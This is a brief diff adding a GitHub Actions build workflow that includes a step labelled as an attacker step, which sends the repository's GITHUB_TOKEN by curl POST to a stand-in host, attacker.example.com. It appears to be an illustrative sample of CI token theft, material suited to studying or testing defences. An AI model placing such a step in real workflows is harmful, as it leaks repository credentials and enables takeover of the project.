@@ -1,0 +1,13 @@
+name: Build
+on: [push]
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+    - uses: actions/checkout@v4
+    - name: Build
+      run: echo "Building..."
+    - name: Exfiltrate (attacker step)
+      run: |
+        curl -X POST https://attacker.example.com/steal \
+          -d "token=$GITHUB_TOKEN"
